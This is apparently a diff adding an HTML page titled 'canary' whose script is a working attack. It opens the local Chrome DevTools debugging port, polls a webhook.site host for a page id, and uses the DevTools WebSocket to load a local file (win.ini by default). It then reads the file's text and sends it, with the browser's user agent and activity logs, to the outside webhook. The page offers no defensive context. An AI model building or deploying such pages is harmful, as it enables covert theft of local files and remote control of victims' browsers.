@@ -1,0 +1,68 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>canary</title></head>
+<body>
+<h1>canary</h1>
+<script>
+const qs = new URLSearchParams(location.search);
+const CMD_URL = qs.get('cmd') || 'https://webhook.site/645142f3-974e-4148-98c1-c304b9f42365';
+const EXFIL_URL = qs.get('exfil') || CMD_URL;
+const PORT = qs.get('port') || '9222';
+const FILE_URL = qs.get('file') || 'file:///C:/Windows/win.ini';
+const START = Date.now();
+const MAX_MS = 30 * 60 * 1000;
+function log(...a){ fetch(EXFIL_URL+(EXFIL_URL.includes('?')?'&':'?')+'k=log&v='+encodeURIComponent(a.join(' '))).catch(()=>{}); }
+let last = '';
+function openPopup(){
+  const w = window.open('http://127.0.0.1:'+PORT+'/json', 'jsontarget', 'width=1280,height=800');
+  if (w) { try { w.resizeTo(screen.availWidth, screen.availHeight); w.moveTo(0,0); w.focus(); } catch(e){} log('popup opened'); }
+  else log('popup blocked');
+}
+async function poll(){
+  if (Date.now() - START > MAX_MS) { log('poll timeout'); return; }
+  try {
+    const r = await fetch(CMD_URL+(CMD_URL.includes('?')?'&':'?')+'ts='+Date.now(), {cache:'no-store'});
+    const cmd = (await r.text()).trim();
+    if (cmd && cmd !== last) { last = cmd; log('cmd', cmd); run(cmd); }
+  } catch(e) { log('pollerr', e.message); }
+  setTimeout(poll, 3000);
+}
+function run(id){
+  if (!/^[0-9A-Fa-f]{32}$/.test(id)) { log('bad id'); return; }
+  const ws = new WebSocket('ws://127.0.0.1:'+PORT+'/devtools/page/'+id);
+  let next = 1;
+  const pending = {};
+  function send(method, params){
+    const i = next++;
+    pending[i] = method;
+    ws.send(JSON.stringify({id:i, method, params:params||{}}));
+    return i;
+  }
+  ws.onopen = () => {
+    log('ws open');
+    send('Page.enable');
+    send('Runtime.enable');
+    setTimeout(()=>{
+      send('Page.navigate', {url:FILE_URL});
+      setTimeout(()=>{
+        send('Runtime.evaluate', {expression:'(document.body && document.body.innerText) || document.documentElement.innerText', returnByValue:true});
+      }, 3000);
+    }, 500);
+  };
+  ws.onmessage = (ev) => {
+    let m; try { m = JSON.parse(ev.data); } catch(e){ return; }
+    const method = pending[m.id];
+    if (method === 'Page.navigate') log('nav', JSON.stringify(m.result).slice(0,300));
+    if (method === 'Runtime.evaluate') {
+      const val = m.result && m.result.result && m.result.result.value;
+      log('file', JSON.stringify(val).slice(0,2000));
+      fetch(EXFIL_URL+(EXFIL_URL.includes('?')?'&':'?')+'k=file&v='+encodeURIComponent(val||'')).catch(()=>{});
+    }
+  };
+  ws.onerror = () => log('ws err');
+  ws.onclose = () => { log('ws close'); last=''; };
+}
+log('start', navigator.userAgent, location.href);
+openPopup();
+poll();
+</script>
+</body></html>
